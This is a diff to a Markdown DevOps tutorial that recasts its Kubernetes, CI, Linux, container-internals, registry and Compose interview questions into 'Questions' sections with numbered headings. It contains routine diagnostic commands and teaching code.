@@ -1425,15 +1465,17 @@ kubectl get pod orders-api-5ff67cf47f-87mds \
 # 0 {"memory":"768Mi"}
 ```
 
-**Interview question**
+### Questions
 
-*What is the difference between `/healthz` (liveness) and `/readyz` (readiness) in your application code?*
+1. How should `/healthz` and `/readyz` differ in your code?
+
+What is the difference between `/healthz` (liveness) and `/readyz` (readiness) in your application code?
+
+#### 1. Separate Liveness from Readiness **Restart versus remove from traffic**
 
 `/healthz` should be cheap and local: it returns `200 OK` if the event loop / process itself is alive and not deadlocked. `/readyz` returns `200 OK` only when the app has finished warming caches, loaded config, opened its first database connection, and is *not* currently draining after `SIGTERM`. Returning `503` from `/readyz` takes the Pod out of rotation without restarting it.
 
 Be careful with checking a *shared* database on every readiness call. If the database is down, every replica becomes "not ready" at the same moment, the Service has no endpoints, and users get a plain connection error instead of your friendly error page or the parts of the site that work without the database. A common middle way: check dependencies until the app was ready once, then report only problems of this Pod itself.
-
-**Answer — separate `/healthz` and `/readyz` logic**
 
 ```javascript
 const state = { everReady: false, draining: false };
@@ -1471,16 +1513,16 @@ print("Liveness /healthz:", healthz())    # Liveness /healthz: 200
 print("Readiness /readyz:", readyz())     # Readiness /readyz: 503
 ```
 
-**Interview question**
+2. A slow-starting Java service restarts forever. What is wrong?
 
-*A Java service needs about 70 seconds to start. Its probes are: `startupProbe` with `periodSeconds: 2` and `failureThreshold: 30`, and a `livenessProbe` with the defaults. The Pod restarts forever, although the application log shows no error, only the start-up messages again and again. What is wrong, and why is a longer `initialDelaySeconds` on the liveness probe the weaker fix?*
+A Java service needs about 70 seconds to start. Its probes are: `startupProbe` with `periodSeconds: 2` and `failureThreshold: 30`, and a `livenessProbe` with the defaults. The Pod restarts forever, although the application log shows no error, only the start-up messages again and again. What is wrong, and why is a longer `initialDelaySeconds` on the liveness probe the weaker fix?
+
+#### 1. Size the Startup Probe Budget **60 s budget, 70 s start**
 
 1. **Do the arithmetic**: the startup probe allows `30 × 2 = 60` seconds. The app needs 70. After 60 seconds the kubelet kills the container, and the next start is not faster.
 2. **How you see it**: `kubectl describe pod` shows `Startup probe failed` followed by `Container api failed startup probe, will be restarted`. The exit code is 137 or 143, not an application error.
 3. **Fix**: raise the threshold with a margin for slow days, for example `failureThreshold: 60` (120 seconds). The probe ends as soon as it succeeds once, so a large value costs nothing on a fast start.
 4. **Why not `initialDelaySeconds`**: that is a *fixed* wait. With 90 seconds, a Pod that starts in 40 is not watched for another 50, and on a slow node 90 may still be too short. The startup probe adapts, the delay does not.
-
-**Answer — does the probe budget cover the start-up time?**
 
 ```javascript
 const budget = ({ periodSeconds, failureThreshold }) => periodSeconds * failureThreshold;
@@ -1497,6 +1539,8 @@ for (const p of [{ periodSeconds: 2, failureThreshold: 30 }, { periodSeconds: 2,
 <a id="12-k8s-config-networking"></a>
 
 ## 12. ConfigMaps, Secrets, Services & Ingress
+
+### Theory
 
 - **ConfigMap** `non-sensitive config` <!-- good -->
 - **Secret** `base64, NOT encrypted` <!-- ok -->
@@ -1573,7 +1617,7 @@ kubectl create configmap api-config --from-literal=LOG_LEVEL=info --dry-run=clie
 >
 > **A `Service` returning `Connection refused` or `503` often has no endpoints.** Check `kubectl get endpointslices -l kubernetes.io/service-name=<service>` first. If the list is empty, the Service's `selector` does not match the Pod labels, or every Pod is failing its `readinessProbe`. If it is not empty, compare `targetPort` with the port the app really listens on.
 
-### Gateway API — the successor of Ingress
+#### Gateway API — the successor of Ingress
 
 For years the most used Ingress controller was the community project **ingress-nginx**. It was **retired in March 2026**: existing installations keep running, but there are no more releases and no more security fixes. If `kubectl get pods -A -l app.kubernetes.io/name=ingress-nginx` finds something in your cluster, plan the move. (F5's own "NGINX Ingress Controller" is a different product and continues.)
 
@@ -1625,13 +1669,15 @@ spec:
 
 For the migration, the official tool `ingress2gateway` translates existing Ingress objects and their ingress-nginx annotations and lists what it could not translate. Read that list: ingress-nginx had surprising defaults (for example, regular expression paths ignore upper and lower case), and a route that depended on one of them changes its behaviour.
 
-**Interview question**
+### Questions
 
-*You updated a ConfigMap key `FEATURE_TIMEOUT_MS` from `2000` to `5000` with `kubectl apply`, but your Python pods still see `2000` in `os.environ`. Why?*
+1. A ConfigMap changed, but Pods still see the old value. Why?
+
+You updated a ConfigMap key `FEATURE_TIMEOUT_MS` from `2000` to `5000` with `kubectl apply`, but your Python pods still see `2000` in `os.environ`. Why?
+
+#### 1. Restart Pods to Reload Environment **Read once at startup**
 
 Linux processes inherit environment variables once at process startup; the kernel never mutates a running process's `environ` when a Kubernetes ConfigMap changes. To pick up the new value, roll the Deployment (`kubectl rollout restart deployment/orders-api`), or use a tool like Kustomize `configMapGenerator` which appends a content hash to the ConfigMap name so every config edit automatically triggers a rolling update.
-
-**Answer — decode Kubernetes base64 Secret values safely**
 
 ```javascript
 const encoded = Buffer.from("super-secret-token").toString("base64");
@@ -1649,9 +1695,9 @@ print("Base64 in YAML:", encoded)   # Base64 in YAML: c3VwZXItc2VjcmV0LXRva2Vu
 print("Decoded value:", decoded)    # Decoded value: super-secret-token
 ```
 
-**Interview question**
+2. Two Services refuse connections. Find both bugs
 
-*Two teams report the same symptom: `wget http://<service>` from another Pod says `Connection refused`. All Pods of both Services are `1/1 Running`. Below is what you see. Find both bugs.*
+Two teams report the same symptom: `wget http://<service>` from another Pod says `Connection refused`. All Pods of both Services are `1/1 Running`. Below is what you see. Find both bugs.
 
 ```text
 NAME              ADDRESSTYPE   PORTS     ENDPOINTS
@@ -1659,12 +1705,12 @@ invoices-2t5z7    IPv4          8080      10.42.0.52,10.42.0.63
 shipping-sxhqd    IPv4          <unset>   <unset>
 ```
 
+#### 1. Check Endpoints Before Ports **Bad selector, wrong port**
+
 1. **`shipping` has no endpoints at all.** The Pods are Ready, so readiness is not the problem; the *selector* is. A typical cause is a typo such as `app: shiping` in the Service. With no endpoints, the node rejects the connection immediately.
 2. **`invoices` has endpoints**, so the selector is right. The connection reaches a Pod and is refused there: nobody listens on 8080. The `targetPort` is wrong (the app listens on 8000), or the app listens only on `127.0.0.1`.
 3. **How to prove it**: go around the Service. `kubectl port-forward pod/<pod> 9000:8000` works, `9000:8080` fails.
 4. **How to avoid it**: give the container port a name (`name: http`) and write `targetPort: http` in the Service. Then there is only one place with the number.
-
-**Answer — the two commands that separate the cases**
 
 ```bash
 # 1. Which labels does the Service want, and which Pods have them?
@@ -1688,6 +1734,8 @@ How your code passes automated CI gates, how to diagnose broken Pods in minutes 
 <a id="13-ci-pipelines"></a>
 
 ## 13. Continuous Integration — The Gate on `main`
+
+### Theory
 
 - **Target runtime** `< 10 minutes` <!-- great -->
 - **Order** `lint → unit → build → integration` <!-- great -->
@@ -1743,15 +1791,17 @@ ruff check . && pytest -q
 >
 > **Never skip CI checks with `--no-verify` or admin override to "ship a quick hotfix".** Hotfixes written under stress are statistically the *most* likely commits to contain a typo or syntax error.
 
-**Interview question**
+### Questions
 
-*Your team's CI pipeline takes 38 minutes per pull request, so developers batch huge PRs and stop running tests early. Which three changes shorten it most without losing test coverage?*
+1. Shorten a 38-minute CI pipeline without losing test coverage
+
+Your team's CI pipeline takes 38 minutes per pull request, so developers batch huge PRs and stop running tests early. Which three changes shorten it most without losing test coverage?
+
+#### 1. Parallelize, Cache and Defer **Slowest job sets the time**
 
 1. **Fail fast and run in parallel**: split lint, unit tests, and frontend/backend suites into parallel jobs so total wall-clock time equals the slowest single job, not the sum.
 2. **Cache dependencies and Docker layers**: enable GitHub Actions dependency caching and BuildKit registry cache (`cache-from` / `cache-to`).
 3. **Move slow end-to-end tests off the inner loop**: keep fast, deterministic unit and contract tests on every push, and run heavy browser/E2E suites on merge queues or nightly schedules.
-
-**Answer — calculate sequential vs parallel CI wall-clock time**
 
 ```javascript
 // Each job starts when everything it needs is finished: the total is the longest path
@@ -1777,16 +1827,16 @@ print(f"Sequential: {sequential}m, Parallelized: {parallel_after_lint}m")
 # Sequential: 18m, Parallelized: 14m
 ```
 
-**Interview question**
+2. Tests fail only on pull requests from forks. What must you refuse?
 
-*CI is green for everyone in your team. A contributor from outside opens a pull request from a fork, and the integration tests fail with `401 Unauthorized` from the payment sandbox. The same commit on a branch in your repository is green. What is different, and which "quick fix" must you refuse?*
+CI is green for everyone in your team. A contributor from outside opens a pull request from a fork, and the integration tests fail with `401 Unauthorized` from the payment sandbox. The same commit on a branch in your repository is green. What is different, and which "quick fix" must you refuse?
+
+#### 1. Keep Secrets Away from Forks **Empty secret, 401 on purpose**
 
 1. **Forks get no secrets.** For a `pull_request` run from a fork, GitHub gives a read-only token and passes no repository secrets. `${{ secrets.SANDBOX_KEY }}` is an empty string, so the sandbox answers 401.
 2. **This is on purpose.** The workflow runs code that a stranger wrote. With secrets available, one line in a test file could send them away.
 3. **The quick fix to refuse**: changing the trigger to `pull_request_target` and checking out the fork's code. That trigger has secrets *and* a token that can write, so you would run the stranger's code with your keys (§30 shows this attack).
 4. **Good fixes**: skip the tests that need a key when the secret is missing and say so in the log; use a fake payment server for pull requests; run the full suite after a maintainer has reviewed the code, or on the merge queue (§29).
-
-**Answer — skip clearly instead of failing strangely**
 
 ```javascript
 const planTests = (env) => {
@@ -1803,6 +1853,8 @@ console.log(planTests({ SANDBOX_KEY: "set" }).run.length);   // 3
 <a id="14-kubectl-debugging"></a>
 
 ## 14. `kubectl` & Debugging Failing Pods
+
+### Theory
 
 - **First command** `kubectl get pods` <!-- great -->
 - **Why it failed** `kubectl describe pod` <!-- great -->
@@ -1856,7 +1908,7 @@ kubectl port-forward pod/orders-api-6d8f7b9c4-k2p9m 8080:8000 -n prod
 >
 > **Always pass `--previous` (`-p`) when checking logs of a `CrashLoopBackOff` Pod.** Without `-p`, `kubectl logs` often returns empty output because the container just restarted 1 second ago.
 
-### Getting a shell when the image has none
+#### Getting a shell when the image has none
 
 A small production image has no `sh`, no `curl`, and no `ps`, so `kubectl exec -it <pod> -- sh` fails. You do not need to rebuild it. `kubectl debug` adds a temporary **ephemeral container** with your own tools to the *running* Pod:
 
@@ -1879,13 +1931,15 @@ wget -qO- http://127.0.0.1:8000/health
 # {"ok":true}
 ```
 
-**Interview question**
+### Questions
 
-*A Pod shows `STATUS: Running`, `READY: 0/1`, and `RESTARTS: 0`. Users get `503 Service Unavailable`. What is happening and how do you confirm it?*
+1. A Pod is Running but 0/1 Ready and users get 503. Why?
+
+A Pod shows `STATUS: Running`, `READY: 0/1`, and `RESTARTS: 0`. Users get `503 Service Unavailable`. What is happening and how do you confirm it?
+
+#### 1. Check the Readiness Probe **Alive but not ready**
 
 The container process is alive and not crashing (hence `Running` and `RESTARTS: 0`), so its liveness probe is passing — or not set. However, its **readiness probe is failing**, which keeps `READY` at `0/1` and removes the Pod from the Service's endpoints, so the Ingress or Gateway answers `503`. Confirm with `kubectl describe pod <name>` (look for `Warning Unhealthy Readiness probe failed`) and test the probe endpoint directly via `kubectl port-forward`.
-
-**Answer — map Pod status to the first debugging command**
 
 ```python
 triage = {
@@ -1898,16 +1952,16 @@ print(triage["CrashLoopBackOff"])
 # kubectl logs <pod> --previous  # inspect crash traceback
 ```
 
-**Interview question**
+2. A program exits with code 0 yet is in `CrashLoopBackOff`. How?
 
-*A Pod is in `CrashLoopBackOff`. `kubectl logs --previous` shows three normal lines and no error. `kubectl describe pod` says `Last State: Terminated, Reason: Completed, Exit Code: 0`. How can a successful program be in a crash loop?*
+A Pod is in `CrashLoopBackOff`. `kubectl logs --previous` shows three normal lines and no error. `kubectl describe pod` says `Last State: Terminated, Reason: Completed, Exit Code: 0`. How can a successful program be in a crash loop?
+
+#### 1. Keep the Main Process Running **Exiting, not failing**
 
 1. **The rule**: a Deployment always has `restartPolicy: Always`. It wants a process that never ends. When the process ends, even with exit code 0, the kubelet starts it again, and after a few rounds it waits longer and longer. `CrashLoopBackOff` means "keeps exiting", not "keeps failing".
 2. **Typical causes**: the image's command is a script that finishes (a migration, a backup); the server was started in the background (`nginx` without `daemon off;`, `npm start &`) and the shell reached its last line; an interactive shell as `CMD` ends at once because it has no input.
 3. **Fix**: if the work is *supposed* to end, use a Job or CronJob (§23). If it is a server, start it in the foreground.
 4. **Reading order for the exit code**: 0 → the process thinks it is finished; 1 → your app reports an error; 137 → killed; 127 or `StartError` → the command does not exist.
-
-**Answer — reproduce it with one line**
 
 ```bash
 kubectl create deployment done --image=alpine:3.23 -- true
@@ -1920,6 +1974,8 @@ kubectl get pods -l app=done
 <a id="15-observability-basics"></a>
 
 ## 15. Observability Basics — Structured Logs, Metrics & Health
+
+### Theory
 
 - **Logs** `JSON to stdout` <!-- great -->
 - **Metrics** `rate, errors, duration` <!-- great -->
@@ -1993,13 +2049,15 @@ log_event("INFO", "order_created", request_id="req_8f2a", order_id=4201, duratio
 >
 > **Never log secrets, Authorization headers, session tokens, or raw PII.** Logs are typically readable by every engineer on the team and stored for 30–90 days in third-party aggregators.
 
-**Interview question**
+### Questions
 
-*Why do production teams alert on metrics rather than logs, and when do you switch from metrics to logs during an outage?*
+1. Why alert on metrics, and when do you switch to logs?
+
+Why do production teams alert on metrics rather than logs, and when do you switch from metrics to logs during an outage?
+
+#### 1. Metrics to Page, Logs to Explain **Cheap, reliable thresholds**
 
 Metrics are pre-aggregated numbers that are cheap to query every 15 seconds and mathematically reliable for thresholds (e.g., "5xx error rate > 1% for 5 minutes"). Logs are expensive to scan in real time and miss silent failures where nothing was logged. During an outage, **metrics** page you and tell you *which service and endpoint* degraded; **traces** show *which downstream call* failed; and **logs** give you the exact stack trace and `request_id` to fix the code.
-
-**Answer — compute RED summary from request records**
 
 ```python
 requests = [
@@ -2015,16 +2073,16 @@ print(f"Rate: {total} req, Errors: {errors}/{total} ({errors/total:.0%}), Max: {
 # Rate: 4 req, Errors: 1/4 (25%), Max: 180ms
 ```
 
-**Interview question**
+2. Dashboards are green but e-mails never arrive. What do you add?
 
-*The error rate on your dashboard is 0.0%, request rate and latency look normal, and support has twenty tickets: "I paid but got no confirmation e-mail." How can all three RED metrics be fine, and what do you add?*
+The error rate on your dashboard is 0.0%, request rate and latency look normal, and support has twenty tickets: "I paid but got no confirmation e-mail." How can all three RED metrics be fine, and what do you add?
+
+#### 1. Watch the Queue and Worker **RED misses background work**
 
 1. **RED measures the requests.** `POST /checkout` answered `200` quickly. The e-mail is sent later, by a worker that reads a queue. The worker is not part of any HTTP request, so its failures never touch the RED numbers.
 2. **What to look at now**: the queue length and, better, the *age of the oldest message*. If the age grows, the worker is stuck or too slow. Then read the worker's logs with the order id from a ticket.
 3. **What to add**: for every queue worker the same three questions with other names: messages processed per second, messages failed, and time from "message written" to "message done". Alert on the age, because it is what the customer feels.
 4. **The deeper gap**: measure the business event itself. `orders_paid` and `confirmations_sent` should run in parallel; a growing difference between them finds bugs that no technical metric shows.
-
-**Answer — the alert rule that would have fired**
 
 ```yaml
 groups:
@@ -2043,6 +2101,8 @@ groups:
 <a id="16-basic-recap"></a>
 
 ## 16. Basic Recap
+
+### Theory
 
 You now have the complete everyday DevOps, Docker, and Kubernetes toolkit for an application developer. Here is the entire Basic track on one screen:
 
@@ -2077,6 +2137,8 @@ What actually happens in the Linux kernel when a container boots, writes files, 
 
 ## 17. Linux Foundations for Developers
 
+### Theory
+
 - **Exit codes** `0 = ok, 128+N = killed by signal N` <!-- great -->
 - **Limits** `ulimit -n = open file descriptors` <!-- good -->
 - **Inspection** `/proc/<pid>/` <!-- great -->
@@ -2095,7 +2157,7 @@ When a process dies from a signal `N`, shells and Kubernetes report exit code `1
 
 > **Interactive animation:** `fd-leak` — rendered by the page script in the HTML version.
 
-### Reading `/proc` and decoding exit codes
+#### Reading `/proc` and decoding exit codes
 
 Every running process exposes its live kernel state under `/proc/<pid>/`: `cmdline` (exact startup args), `environ` (inherited env vars), `fd/` (every open socket/file), and `limits` (soft/hard resource caps).
 
@@ -2134,15 +2196,17 @@ grep "Max open files" /proc/1/limits
 >
 > **What interviewers probe:** "A container exited with code 137 — was it definitely OOMKilled?" Not necessarily! Exit 137 simply means `SIGKILL` (128 + 9). It could be the OOM killer, *or* `kubelet` sending `SIGKILL` because the app ignored `SIGTERM` for 30 seconds. Always check `OOMKilled: true/false` in `kubectl describe pod`.
 
-**Interview question**
+### Questions
 
-*Your Go microservice suddenly logs `accept tcp [::]:8080: accept4: too many open files` under peak load, while CPU is at 15% and RAM is at 30%. What caused it and how do you investigate?*
+1. A service hits "too many open files" at low CPU. Investigate it
+
+Your Go microservice suddenly logs `accept tcp [::]:8080: accept4: too many open files` under peak load, while CPU is at 15% and RAM is at 30%. What caused it and how do you investigate?
+
+#### 1. Inspect File Descriptor Usage **Per-process limit exhausted**
 
 The service exhausted its per-process file descriptor limit (`RLIMIT_NOFILE`), usually because outbound HTTP responses weren't closed (`defer resp.Body.Close()`), a DB pool wasn't bounded, or `ulimit -n` was left at a tiny default like `1024`. Inspect `ls /proc/<pid>/fd | wc -l` and `ss -s` to see whether leaked sockets are stuck in `ESTABLISHED` or `CLOSE_WAIT`, fix the leak in app code, and verify the container's `nofile` limit.
 
 This became more common with an upgrade: up to Docker 28, containers normally ran with a limit of about one million open files. Since Docker Engine 29 (containerd 2.1.5) they get the system default, a soft limit of `1024`. A service that needs thousands of connections must now ask for more, with `--ulimit nofile=65536:65536`, with `ulimits:` in Compose, or by raising its own soft limit at start (Go programs do this by themselves).
-
-**Answer — inspect FD pressure threshold in Python**
 
 ```javascript
 // Linux: count the open files of this process and compare with its own limit
@@ -2166,17 +2230,17 @@ print(f"FD usage: {open_fds}/{soft_limit} ({pct:.1f}%) - alert={pct > 80}")
 # FD usage: 980/1024 (95.7%) - alert=True
 ```
 
-**Interview question**
+2. The disk is full but `du` finds only 40 GB. Recover the space
 
-*`df -h` says the disk is 100% full. You run `du -sh /*` and find only 40 GB of files on a 100 GB disk. Yesterday someone deleted a huge log file with `rm`. Where are the missing 60 GB, and how do you get them back without a reboot?*
+`df -h` says the disk is 100% full. You run `du -sh /*` and find only 40 GB of files on a 100 GB disk. Yesterday someone deleted a huge log file with `rm`. Where are the missing 60 GB, and how do you get them back without a reboot?
+
+#### 1. Find Deleted Files Still Open **No reboot needed**
 
 1. **A file name and its data are two things.** `rm` removes the name. The data stays as long as any process has the file open, because that process still holds a file descriptor.
 2. **`du` walks through names**, so it does not see the file. **`df` asks the file system** how many blocks are in use, so it does.
 3. **Find it**: look for `(deleted)` in `/proc/<pid>/fd`, or use `lsof +L1`.
 4. **Get the space back**: restart the process, or empty the file through the descriptor with `: > /proc/<pid>/fd/<n>` when a restart must wait.
 5. **Prevent it**: rotate with a tool that tells the process to reopen its log, or better, log to stdout (§8).
-
-**Answer — the whole story in a 100 MB test directory**
 
 ```bash
 df -h /data | tail -1          # tmpfs   100.0M   60.0M   40.0M  60% /data
@@ -2192,6 +2256,8 @@ df -h /data | tail -1          # tmpfs   100.0M       0  100.0M   0% /data
 <a id="18-container-internals"></a>
 
 ## 18. Container Internals: OverlayFS, Namespaces & cgroups v2
+
+### Theory
 
 - **Filesystem** `OverlayFS (copy-on-write)` <!-- great -->
 - **Isolation** `7 Linux namespaces` <!-- good -->
@@ -2213,7 +2279,7 @@ In §4 and §5 we used the hotel-room and layer-cake mental models. Under the ho
 
 > **Interactive animation:** `container-lifecycle` — rendered by the page script in the HTML version.
 
-### Why CPU limits cause unexpected tail latency
+#### Why CPU limits cause unexpected tail latency
 
 Suppose a 4-thread web server has a CPU limit of `500m` (`50 ms` per `100 ms` CFS period). If all 4 threads burst simultaneously, they burn through the entire `50 ms` quota in just `12.5 ms` of wall-clock time — and the kernel **freezes all 4 threads for the remaining `87.5 ms`** until the next period! That single pause turns a 15 ms p99 request into a 102 ms outlier.
 
@@ -2248,7 +2314,7 @@ cat /sys/fs/cgroup/cpu.stat
 >
 > **What interviewers probe:** "Why does your app get CPU-throttled in Kubernetes even when Grafana shows average CPU usage at only 25% of its limit?" Because average CPU is measured over 15–60 seconds, while Linux CFS enforces CPU quotas over **100 ms slices**. Short multi-threaded bursts exhaust a 100 ms slice in milliseconds and get frozen for the rest of the slice.
 
-### User namespaces — root inside, nobody outside
+#### User namespaces — root inside, nobody outside
 
 The `user` namespace is the newest line of defence that application teams can switch on. Without it, UID 0 in the container is the real UID 0 on the node. With it, every Pod gets its own range of host user ids:
 
@@ -2275,13 +2341,15 @@ kubectl exec build-worker -- cat /proc/self/uid_map
 # read it as: UID 0 inside = UID 567148544 on the node, for a range of 65536 ids
 ```
 
-**Interview question**
+### Questions
 
-*You run `rm -rf /tmp/huge-cache` in a new `RUN` step of your Dockerfile, yet the final image size does not decrease by a single byte. Explain why using OverlayFS.*
+1. Why does `rm -rf` in a later `RUN` step not shrink the image?
+
+You run `rm -rf /tmp/huge-cache` in a new `RUN` step of your Dockerfile, yet the final image size does not decrease by a single byte. Explain why using OverlayFS.
+
+#### 1. Trace the OverlayFS Whiteout **Bytes stay in lower layer**
 
 Each `RUN` instruction commits a new read-only layer. In OverlayFS, removing a file that exists in a lower layer does not erase it from that lower layer; it creates a tiny whiteout entry (a `0/0` character device) in the upper layer that hides the file from the merged view. The bytes remain in the lower layer and are still pushed and pulled over the network.
-
-**Answer — inspect OverlayFS whiteout effect**
 
 ```python
 layers_mb = {"base": 80, "download_archive": 200, "rm_archive_whiteout": 0}
@@ -2291,17 +2359,17 @@ print(f"Visible: {visible_disk_mb} MB, Shipped: {actual_image_mb} MB")
 # Visible: 80 MB, Shipped: 280 MB
 ```
 
-**Interview question**
+2. Node.js is OOMKilled while its heap stays small. What uses memory?
 
-*A Node.js service has `limits.memory: 256Mi`. To be safe, the team starts it with `--max-old-space-size=200`. It is still `OOMKilled` twice a day, and there is no "JavaScript heap out of memory" message. The heap graph shows a constant 30 MB. What uses the memory?*
+A Node.js service has `limits.memory: 256Mi`. To be safe, the team starts it with `--max-old-space-size=200`. It is still `OOMKilled` twice a day, and there is no "JavaScript heap out of memory" message. The heap graph shows a constant 30 MB. What uses the memory?
+
+#### 1. Count Memory Outside the Heap **Flag caps only V8 heap**
 
 1. **The flag limits only the V8 heap**, the place for JavaScript objects. The kernel counts *all* memory of the container against `memory.max`.
 2. **Outside the heap** there are: `Buffer` data (uploads, images, response bodies), native libraries (`sharp`, TLS), thread stacks, and files written to an `emptyDir` with `medium: Memory`.
 3. **No error message** appears, because V8 never reached its limit. The kernel killed the process from outside: `SIGKILL`, exit 137.
 4. **What to measure**: `process.memoryUsage()` and compare `rss` with `heapUsed`. If `external` or `arrayBuffers` grows, search for buffers that are kept in a list or a cache, or for streams that are read faster than they are written.
 5. **A useful rule**: heap limit at about 50–70% of the container limit, and an alert on `container_memory_working_set_bytes` at 80%.
-
-**Answer — 30 lines of buffers, 4 MB of heap**
 
 ```bash
 cat leak.js
@@ -2322,6 +2390,8 @@ docker inspect leak --format 'exit={{.State.ExitCode}} oom={{.State.OOMKilled}}'
 <a id="19-registries-digests"></a>
 
 ## 19. Registries, Tags, Content Digests & Multi-Arch Builds
+
+### Theory
 
 - **Tag** `mutable pointer` <!-- ok -->
 - **Digest** `immutable sha256:...` <!-- great -->
@@ -2372,7 +2442,7 @@ docker buildx imagetools inspect ghcr.io/acme/api:1.4.2
 >
 > **Never deploy `:latest` (or any mutable tag like `:main`) to production.** If a node restarts and pulls `:latest`, half your fleet can silently end up running v2 while the other half runs v1, and `kubectl rollout undo` cannot even roll back reliably.
 
-### Pull limits, mirrors, and images that disappear
+#### Pull limits, mirrors, and images that disappear
 
 A registry is an external dependency of every deploy and of every node that starts. Plan for its limits:
 
@@ -2382,13 +2452,15 @@ A registry is an external dependency of every deploy and of every node that star
 4. **Copy what you depend on**: public images get moved, renamed, or put behind a paid plan. For base images and Helm charts that production needs, keep a copy under your own name.
 5. **Clean up with care**: a retention rule that deletes "untagged images older than 30 days" also deletes the image a Deployment uses by digest. Exclude everything that is running.
 
-**Interview question**
+### Questions
 
-*You built an image on your M3 MacBook (`docker build -t acme/api:1.0 .`), pushed it to ECR, and deployed it to an x86_64 EKS cluster. The Pod immediately enters `CrashLoopBackOff` with `exec /app/server: exec format error`. Why?*
+1. A Mac-built image crashes with `exec format error`. Why?
+
+You built an image on your M3 MacBook (`docker build -t acme/api:1.0 .`), pushed it to ECR, and deployed it to an x86_64 EKS cluster. The Pod immediately enters `CrashLoopBackOff` with `exec /app/server: exec format error`. Why?
+
+#### 1. Build for the Target Platform **ARM64 binary on x86_64**
 
 `docker build` defaulted to your host's architecture (`linux/arm64`). When the x86_64 Linux kernel tried to execute an ARM64 ELF binary, it rejected it with `ENOEXEC` (`exec format error`). Fix it by building with `docker buildx build --platform linux/amd64,linux/arm64 --push` (and preferably building all production images in CI, not on developer laptops). The exit code of this failure is `255`, because the container could not even start its program.
-
-**Answer — validate image reference pins a digest**
 
 ```javascript
 // A policy check for CI: every image in a manifest must be pinned by a complete digest
@@ -2408,16 +2480,16 @@ print(is_pinned("ghcr.io/acme/api:latest"))                    # False
 print(is_pinned("ghcr.io/acme/api:1.4.2@sha256:7d3e9f8c"))     # True
 ```
 
-**Interview question**
+2. Only new nodes hit the image pull rate limit. Explain and fix
 
-*Monday 09:00: the cluster autoscaler adds twelve nodes. On all of them, Pods hang in `ImagePullBackOff` with `429 Too Many Requests – toomanyrequests: You have reached your unauthenticated pull rate limit`. The Pods on old nodes run fine. Explain why only the new nodes fail, how you end the incident, and how you make it impossible.*
+Monday 09:00: the cluster autoscaler adds twelve nodes. On all of them, Pods hang in `ImagePullBackOff` with `429 Too Many Requests – toomanyrequests: You have reached your unauthenticated pull rate limit`. The Pods on old nodes run fine. Explain why only the new nodes fail, how you end the incident, and how you make it impossible.
+
+#### 1. Authenticate the Image Pulls **One shared IP, no login**
 
 1. **Why only the new nodes**: old nodes have the image on disk and do not need the registry. New nodes must download everything, including the DaemonSet images, all at the same time and from one shared IP address. One hundred pulls are used up quickly.
 2. **End the incident**: give the nodes a login. An `imagePullSecret` with a paid or at least a free account changes the limit immediately, because it counts per account and not per address. If you have the image in your own registry, point the Deployment there.
 3. **Make it impossible**: production images never come from Docker Hub directly but through your own registry or a pull-through cache. This also protects you when Docker Hub is down.
 4. **How to notice earlier**: the registry sends the remaining number in a response header; check it in CI.
-
-**Answer — read the remaining pulls without using one**
 
 ```bash
 TOKEN=$(curl -s "https://auth.docker.io/token?service=registry.docker.io&scope=repository:ratelimitpreview/test:pull" | jq -r .token)
@@ -2430,6 +2502,8 @@ curl -s --head -H "Authorization: Bearer $TOKEN" https://registry-1.docker.io/v2
 <a id="20-local-microservices"></a>
 
 ## 20. Local Microservices with Compose
+
+### Theory
 
 - **Service DNS** `http://payments:8001` <!-- great -->
 - **Optional services** `profiles: [debug, workers]` <!-- good -->
@@ -2507,13 +2581,15 @@ docker compose --profile observability up -d jaeger
 >
 > **Never hardcode `localhost:8000` for service-to-service URLs.** Inside container A, `localhost` is container A — not container B. Always inject service URLs via environment variables (`ORDERS_URL=http://orders:8000`).
 
-**Interview question**
+### Questions
 
-*In a Compose stack with `gateway` and `orders`, `gateway` fails with `ECONNREFUSED 127.0.0.1:8000`, even though `orders` exposes port `8000`. Why?*
+1. `gateway` gets `ECONNREFUSED` calling `orders` in Compose. Why?
+
+In a Compose stack with `gateway` and `orders`, `gateway` fails with `ECONNREFUSED 127.0.0.1:8000`, even though `orders` exposes port `8000`. Why?
+
+#### 1. Call Services by Name **`localhost` is the caller**
 
 `gateway` is calling `localhost:8000` (`127.0.0.1`), which loops back to `gateway`'s own network namespace. Because each container gets its own network namespace, `gateway` must call `http://orders:8000` using Compose's embedded DNS server.
-
-**Answer — resolve service URL from environment with safe fallback**
 
 ```javascript
 // Fail at start-up with a clear message instead of failing later with ECONNREFUSED
@@ -2539,16 +2615,16 @@ orders_url = os.environ.get("ORDERS_URL", "http://orders:8000")
 print("Calling:", orders_url)   # Calling: http://orders:8000
 ```
 
-**Interview question**
+2. A slim image turns a working service unhealthy. Find out why
 
-*You move a service from `python:3.14` to `python:3.14-slim`. `docker compose up` now ends with `dependency failed to start: container shop-orders-1 is unhealthy`. But the service answers when you call it from the host. Its healthcheck is `curl -f http://localhost:8000/health`. What is wrong, and how do you find it in one command?*
+You move a service from `python:3.14` to `python:3.14-slim`. `docker compose up` now ends with `dependency failed to start: container shop-orders-1 is unhealthy`. But the service answers when you call it from the host. Its healthcheck is `curl -f http://localhost:8000/health`. What is wrong, and how do you find it in one command?
+
+#### 1. Read the Health Check Log **`curl` is missing**
 
 1. **The app is fine, the check is broken.** A healthcheck runs *inside* the container. The slim image contains no `curl`, so the check itself cannot start, and Docker counts that as a failure.
 2. **One command shows it**: Docker keeps the output of the last five checks in `.State.Health.Log`.
 3. **Fix**: use a tool that is in the image (`python`, `node`, `wget` in Alpine, `pg_isready` in Postgres), or give your program a small `healthcheck` subcommand. Do not install `curl` only for this.
 4. **Two more traps**: use `127.0.0.1` instead of `localhost`, because `localhost` can resolve to the IPv6 address `::1` where the server does not listen. And remember that a Docker `HEALTHCHECK` is ignored by Kubernetes, which uses the probes from §11.
-
-**Answer — read the health log**
 
 ```bash
 docker inspect shop-orders-1 --format '{{json .State.Health.Log}}' | jq -r '.[-1].Output'
@@ -2558,6 +2634,8 @@ docker inspect shop-orders-1 --format '{{json .State.Health.Log}}' | jq -r '.[-1
 <a id="21-production-containers"></a>
 
 ## 21. Hardening Production Containers
+
+### Theory
 
 - **User** `runAsNonRoot: true` <!-- great -->
 - **Filesystem** `readOnlyRootFilesystem: true` <!-- great -->
@@ -2622,7 +2700,7 @@ trivy image --severity HIGH,CRITICAL --exit-code 1 ghcr.io/acme/api:1.4.2
 >
 > **Never use `privileged: true` in an application Pod.** A privileged container disables seccomp, grants every Linux capability, and exposes host devices — it is effectively root on the host node.
 
-### Enforce it for the whole namespace
+#### Enforce it for the whole namespace
 
